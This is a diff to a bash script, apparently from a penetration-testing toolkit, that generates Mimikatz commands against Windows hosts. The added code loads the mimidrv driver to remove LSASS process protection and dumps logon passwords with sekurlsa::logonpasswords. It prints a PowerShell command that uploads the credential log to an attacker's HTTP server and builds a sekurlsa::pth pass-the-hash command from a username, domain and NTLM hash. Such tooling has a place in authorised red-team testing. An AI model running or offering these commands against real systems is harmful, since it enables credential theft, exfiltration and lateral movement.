@@ -168,12 +168,62 @@ write_ntlm_hash_to_file() {
 download_mimikatz() {
     cp /usr/share/windows-resources/mimikatz/x64/mimikatz.exe .
     generate_windows_download "mimikatz.exe"
+    cp /usr/share/windows-resources/mimikatz/x64/mimidrv.sys .
+    generate_windows_download "mimidrv.sys"
 }
 
 run_mimikatz_logonpasswords() {
-    if [[ -z "$mimikatz_log" ]]; then
-        mimikatz_log=mimikatz_logonpasswords.log
-    fi
-    echo '.\mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" exit > '"$mimikatz_log"';'
+    prepare_mimikatz
+    echo ".\\$mimikatz_exe_filename \"$mimikatz_privilege_debug\" \"$mimikatz_mimidrv\" \"$mimikatz_processprotect\" \"$mimikatz_logonpasswords\" exit > $mimikatz_log"
     echo 'iwr -Uri http://'$http_ip':'$http_port'/'"$mimikatz_log"' -Infile '"$mimikatz_log"' -Method Put;'
+}
+
+prepare_mimikatz() {
+    if [[ -z $mimikatz_log ]]; then
+        mimikatz_log="mimikatz.log"
+    fi
+    if [[ -z $mimikatz_exe_filename ]]; then
+        mimikatz_exe_filename="mimikatz.exe"
+    fi
+    if [[ -z $mimikatz_privilege_debug ]]; then
+        mimikatz_privilege_debug="privilege::debug"
+    fi
+    if [[ -z $mimikatz_mimidrv ]]; then
+        mimikatz_mimidrv="!+"
+    fi
+    if [[ -z $mimikatz_processprotect ]]; then
+        mimikatz_processprotect="!processprotect /process:lsass.exe /remove"
+    fi
+    if [[ -z $mimikatz_logonpasswords ]]; then
+        mimikatz_logonpasswords="sekurlsa::logonpasswords"
+    fi
+    if [[ -z $mimikatz_pth ]]; then
+        mimikatz_pth="sekurlsa::pth"
+    fi
+}
+
+run_mimikatz_pth() {
+    prepare_mimikatz    
+
+    local mimikatz_target_domain=""
+    if [[ ! -z $domain ]]; then
+        mimikatz_target_domain="/domain:$domain"
+    fi
+    local mimikatz_target_username=""
+    if [[ ! -z $username ]]; then
+        mimikatz_target_username="/user:$username"
+    fi
+    local  mimikatz_ntlm_hash=""
+    if [[ ! -z $ntlm_hash ]]; then
+        mimikatz_ntlm_hash="/ntlm:$ntlm_hash"
+    fi
+    local mimikatz_run_program=""
+    if [[ ! -z $mimikatz_target_program ]]; then
+        mimikatz_run_program="/run:\\\"$mimikatz_target_program\\\""
+    fi
+    local powershell_stop_parsing=""
+    if [[ $current_shell == "powershell" ]]; then
+        powershell_stop_parsing="--%"
+    fi
+    echo ".\\$mimikatz_exe_filename  $powershell_stop_parsing \"$mimikatz_privilege_debug\" \"$mimikatz_pth $mimikatz_target_username $mimikatz_target_domain $mimikatz_ntlm_hash $mimikatz_run_program\" exit"
 }
